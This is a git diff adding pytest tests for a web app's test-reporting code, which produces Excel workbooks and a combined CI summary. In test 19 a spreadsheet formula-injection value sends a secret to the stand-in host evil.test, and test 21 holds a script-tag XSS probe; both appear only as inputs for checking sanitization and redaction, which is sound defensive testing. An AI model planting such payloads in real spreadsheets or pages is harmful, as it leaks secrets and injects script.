@@ -717,3 +717,316 @@ class TestPhase7B5Reporting:
         for sheet in wb.sheetnames:
             text = "\n".join(str(c.value or "") for row in wb[sheet].iter_rows() for c in row)
             assert pw not in text
+
+
+@pytest.mark.framework
+class TestPhase7E1ReportingParity:
+    """Offline validation for Phase 7E.1 four Excel workbooks & combined CI summary."""
+
+    def test_16_four_excel_workbooks_generated_with_exact_names_and_six_sheets(self, tmp_path: Path):
+        inv = load_approved_live_selenium_inventory()
+        report = build_canonical_report(
+            executed_results=_make_full_38_results(inv),
+            inventory=inv,
+            scheduled_ids=inv.keys(),
+            collected_count=38,
+            target_host="harshav-info.github.io",
+            generated_at_utc="2026-12-11T12:00:00Z",
+        )
+        paths = generate_all_reports(report, tmp_path)
+
+        # Preserve existing report.xlsx AND emit all four required workbooks
+        assert paths["xlsx"].name == "report.xlsx" and paths["xlsx"].is_file()
+        assert paths["automation_report_xlsx"].name == "Automation_Test_Report.xlsx"
+        assert paths["failed_xlsx"].name == "Failed_Test_Cases.xlsx"
+        assert paths["passed_xlsx"].name == "Passed_Test_Cases.xlsx"
+        assert paths["summary_xlsx"].name == "Summary_Report.xlsx"
+
+        wb_main = load_workbook(paths["automation_report_xlsx"])
+        assert wb_main.sheetnames == [
+            "Executed Test Cases",
+            "Passed Tests",
+            "Failed Tests",
+            "Skipped Tests",
+            "Execution Metrics",
+            "Defect Summary",
+        ]
+        headers = [c.value for c in wb_main["Executed Test Cases"][1]]
+        for required_col in (
+            "Test ID",
+            "Module",
+            "Test Name",
+            "Status",
+            "Execution Time",
+            "Priority",
+            "Expected Result",
+            "Actual Result",
+            "Failure Reason",
+        ):
+            assert required_col in headers
+        assert wb_main["Executed Test Cases"].max_row == 39
+        assert wb_main["Passed Tests"].max_row == 39
+        assert wb_main["Failed Tests"].max_row == 1
+        assert wb_main["Skipped Tests"].max_row == 1
+        assert wb_main["Defect Summary"].max_row == 1
+
+        wb_pass = load_workbook(paths["passed_xlsx"])
+        assert wb_pass["Passed Tests"].max_row == 39
+
+        wb_fail = load_workbook(paths["failed_xlsx"])
+        assert wb_fail["Failed Tests"].max_row == 1
+
+        wb_sum = load_workbook(paths["summary_xlsx"])
+        assert wb_sum.sheetnames == ["Execution Summary", "Module Statistics"]
+        metrics = {row[0].value: row[1].value for row in wb_sum["Execution Summary"].iter_rows(min_row=2)}
+        assert metrics["Total Scheduled"] == 38
+        assert metrics["Passed (Total)"] == 38
+        assert metrics["Failed (Total)"] == 0
+        assert metrics["Pass Percentage"] == "100.0%"
+        assert wb_sum["Module Statistics"].max_row > 2
+
+    def test_17_excel_filtering_passed_failed_skipped_and_defect_summary(self, tmp_path: Path):
+        inv = load_approved_live_selenium_inventory()
+        results = _make_full_38_results(inv)
+        # Synthesize 2 failures (app + infra), 1 skipped, 1 blocked
+        results[0].execution_outcome = "failed_app"
+        results[0].display_status = "FAILED_APP"
+        results[0].failure_reason = "AssertionError: expected 75.00"
+        results[1].execution_outcome = "failed_infra"
+        results[1].display_status = "FAILED_INFRA"
+        results[1].failure_reason = "WebDriverException: net::ERR_TIMED_OUT"
+        results[2].execution_outcome = "skipped"
+        results[2].display_status = "SKIPPED"
+        results[2].failure_reason = "QA_EMAIL not set"
+        results[3].execution_outcome = "blocked"
+        results[3].display_status = "BLOCKED"
+        results[3].failure_reason = "Setup failure"
+
+        report = build_canonical_report(
+            executed_results=results,
+            inventory=inv,
+            scheduled_ids=inv.keys(),
+            collected_count=38,
+            generated_at_utc="2026-12-11T12:00:00Z",
+        )
+        paths = generate_all_reports(report, tmp_path)
+
+        wb_main = load_workbook(paths["automation_report_xlsx"])
+        assert wb_main["Executed Test Cases"].max_row == 39
+        assert wb_main["Passed Tests"].max_row == 35  # 34 passed + header
+        assert wb_main["Failed Tests"].max_row == 3   # 2 failed + header
+        assert wb_main["Skipped Tests"].max_row == 2  # 1 skipped + header
+        assert wb_main["Defect Summary"].max_row == 4  # 2 failed + 1 blocked + header
+
+        wb_fail = load_workbook(paths["failed_xlsx"])
+        assert wb_fail["Failed Tests"].max_row == 3
+        failed_ids = [row[0].value for row in wb_fail["Failed Tests"].iter_rows(min_row=2)]
+        assert failed_ids == [results[0].case_id, results[1].case_id]
+
+        wb_pass = load_workbook(paths["passed_xlsx"])
+        assert wb_pass["Passed Tests"].max_row == 35
+
+    def test_18_excel_empty_collections_and_missing_optional_fields(self, tmp_path: Path):
+        inv = load_approved_live_selenium_inventory()
+        empty_report = build_canonical_report(
+            executed_results=[],
+            inventory=inv,
+            scheduled_ids=[],
+            collected_count=0,
+            generated_at_utc="2026-12-11T12:00:00Z",
+        )
+        paths = generate_all_reports(empty_report, tmp_path)
+        for key in ("automation_report_xlsx", "failed_xlsx", "passed_xlsx", "summary_xlsx"):
+            wb = load_workbook(paths[key])
+            assert len(wb.sheetnames) >= 1
+        assert load_workbook(paths["automation_report_xlsx"])["Executed Test Cases"].max_row == 1
+
+        from e2e.reporting.generators import (
+            write_automation_test_report_xlsx,
+            write_failed_cases_xlsx,
+            write_passed_cases_xlsx,
+            write_summary_report_xlsx,
+        )
+
+        # Missing optional fields must not crash or fabricate expected/actual text
+        minimal = {
+            "run_metadata": {},
+            "summary": {"n_scheduled": 1, "passed": 0, "failed_app": 1},
+            "reconciliation": {"executed": 1},
+            "results": [
+                {
+                    "case_id": "BA-MIN-001",
+                    "execution_outcome": "failed_app",
+                    "display_status": "FAILED_APP",
+                }
+            ],
+        }
+        min_dir = tmp_path / "minimal"
+        write_automation_test_report_xlsx(minimal, min_dir / "Automation_Test_Report.xlsx")
+        failed_p = write_failed_cases_xlsx(minimal, min_dir / "Failed_Test_Cases.xlsx")
+        write_passed_cases_xlsx(minimal, min_dir / "Passed_Test_Cases.xlsx")
+        write_summary_report_xlsx(minimal, min_dir / "Summary_Report.xlsx")
+        wb_f = load_workbook(failed_p)
+        row = [c.value for c in wb_f["Failed Tests"][2]]
+        assert row[0] == "BA-MIN-001"
+        assert row[5] is None or row[5] == ""  # Expected Result not fabricated
+
+    def test_19_excel_formula_injection_and_secret_redaction_across_all_four_workbooks(self, tmp_path: Path):
+        inv = load_approved_live_selenium_inventory()
+        secret = "TopSecretQA#442"
+        results = _make_full_38_results(inv)
+        results[0].execution_outcome = "failed_app"
+        results[0].display_status = "FAILED_APP"
+        results[0].failure_reason = f"=HYPERLINK(\"https://evil.test/{secret}\")"
+        results[1].description = f"+1+1 leaked {secret}"
+
+        report = build_canonical_report(
+            executed_results=results,
+            inventory=inv,
+            scheduled_ids=inv.keys(),
+            collected_count=38,
+            secrets=(secret,),
+            generated_at_utc="2026-12-11T12:00:00Z",
+        )
+        paths = generate_all_reports(report, tmp_path, secrets=(secret,))
+        for key in ("automation_report_xlsx", "failed_xlsx", "passed_xlsx", "summary_xlsx"):
+            wb = load_workbook(paths[key])
+            for name in wb.sheetnames:
+                for row in wb[name].iter_rows():
+                    for cell in row:
+                        val = str(cell.value or "")
+                        assert secret not in val
+                        if val.startswith("="):
+                            pytest.fail(f"Unsanitized formula cell in {key}/{name}: {val}")
+
+    def test_20_combined_ci_summary_merges_no_auth_and_auth_without_double_counting(self):
+        from e2e.reporting.ci_summary import build_combined_ci_summary
+
+        inv = load_approved_live_selenium_inventory()
+        no_auth_ids = sorted(
+            cid for cid, e in inv.items() if str(e.get("requires_qa_account_or_data", "")).lower() == "none"
+        )
+        auth_ids = sorted(set(inv.keys()) - set(no_auth_ids))
+        assert len(no_auth_ids) == 6 and len(auth_ids) == 32
+
+        all_res = {r.case_id: r for r in _make_full_38_results(inv)}
+        no_auth_rep = build_canonical_report(
+            executed_results=[all_res[c] for c in no_auth_ids],
+            inventory=inv,
+            scheduled_ids=no_auth_ids,
+            collected_count=6,
+            generated_at_utc="2026-12-11T12:00:00Z",
+        )
+        # Include an overlapping duplicate case_id intentionally to prove deduplication
+        auth_rep = build_canonical_report(
+            executed_results=[all_res[c] for c in auth_ids],
+            inventory=inv,
+            scheduled_ids=auth_ids,
+            collected_count=32,
+            generated_at_utc="2026-12-11T12:01:00Z",
+        )
+        auth_rep["results"].append(no_auth_rep["results"][0])
+
+        md = build_combined_ci_summary(
+            no_auth_report=no_auth_rep,
+            auth_report=auth_rep,
+            deployment_url="https://harshav-info.github.io/Bio-analyzer-app/",
+            build_status="success",
+            deploy_status="success",
+            no_auth_job_status="success",
+            auth_job_status="success",
+            run_url="https://github.com/Harshav-info/Bio-analyzer-app/actions/runs/999",
+            generated_at_utc="2026-12-11T12:02:00Z",
+        )
+        assert "| Total Live Test Cases | 38 |" in md
+        assert "| Executed | 38 |" in md
+        assert "| Passed | 38 |" in md
+        assert "| Full Coverage (`PASS`) | 35 |" in md
+        assert "| Partial Coverage (`PARTIAL`) | 3 |" in md
+        assert "| Pass Percentage (of 38 total live cases) | 100.0% |" in md
+        assert "COMPLETE (38/38 live cases accounted)" in md
+        assert "30-day retention" in md
+
+    def test_21_combined_ci_summary_handles_missing_suite_and_escapes_markdown_and_secrets(self):
+        from e2e.reporting.ci_summary import build_combined_ci_summary
+
+        inv = load_approved_live_selenium_inventory()
+        no_auth_ids = sorted(
+            cid for cid, e in inv.items() if str(e.get("requires_qa_account_or_data", "")).lower() == "none"
+        )
+        all_res = {r.case_id: r for r in _make_full_38_results(inv)}
+        secret = "SecretPW!882"
+        all_res[no_auth_ids[0]].execution_outcome = "failed_app"
+        all_res[no_auth_ids[0]].display_status = "FAILED_APP"
+        all_res[no_auth_ids[0]].failure_reason = f"Pipe | <script>alert(1)</script> {secret}"
+
+        no_auth_rep = build_canonical_report(
+            executed_results=[all_res[c] for c in no_auth_ids],
+            inventory=inv,
+            scheduled_ids=no_auth_ids,
+            collected_count=6,
+            secrets=(secret,),
+            generated_at_utc="2026-12-11T12:00:00Z",
+        )
+        md = build_combined_ci_summary(
+            no_auth_report=no_auth_rep,
+            auth_report=None,
+            deployment_url="https://harshav-info.github.io/Bio-analyzer-app/",
+            build_status="success",
+            deploy_status="success",
+            no_auth_job_status="failure",
+            auth_job_status="skipped",
+            secrets=(secret,),
+            generated_at_utc="2026-12-11T12:02:00Z",
+        )
+        assert "INCOMPLETE (missing suite report)" in md
+        assert "| Pass Percentage (of 38 total live cases) | 100.0% |" not in md
+        assert "| Failed (`failed_app` + `failed_infra`) | 1 (1 app / 0 infra) |" in md
+        assert secret not in md
+        assert "<script>" not in md
+        assert r"\<script\>" in md
+        assert "`bioanalyzer-e2e-reports-authenticated`: **Not available**" in md
+
+    def test_22_combined_ci_summary_cli_writes_output_file_cleanly(self, tmp_path: Path):
+        from e2e.reporting.ci_summary import main as ci_summary_main
+
+        inv = load_approved_live_selenium_inventory()
+        no_auth_ids = sorted(
+            cid for cid, e in inv.items() if str(e.get("requires_qa_account_or_data", "")).lower() == "none"
+        )
+        all_res = {r.case_id: r for r in _make_full_38_results(inv)}
+        rep = build_canonical_report(
+            executed_results=[all_res[c] for c in no_auth_ids],
+            inventory=inv,
+            scheduled_ids=no_auth_ids,
+            collected_count=6,
+            generated_at_utc="2026-12-11T12:00:00Z",
+        )
+        no_auth_json = tmp_path / "no_auth_results.json"
+        no_auth_json.write_text(json.dumps(rep), encoding="utf-8")
+        out_md = tmp_path / "step_summary.md"
+
+        rc = ci_summary_main(
+            [
+                "--no-auth-json",
+                str(no_auth_json),
+                "--auth-json",
+                str(tmp_path / "missing_auth.json"),
+                "--deployment-url",
+                "https://harshav-info.github.io/Bio-analyzer-app/",
+                "--build-status",
+                "success",
+                "--deploy-status",
+                "success",
+                "--no-auth-status",
+                "success",
+                "--auth-status",
+                "success",
+                "--output",
+                str(out_md),
+            ]
+        )
+        assert rc == 0
+        written = out_md.read_text(encoding="utf-8")
+        assert "## BioAnalyzer — Live Selenium E2E Combined Summary" in written
+        assert "| Executed | 6 |" in written
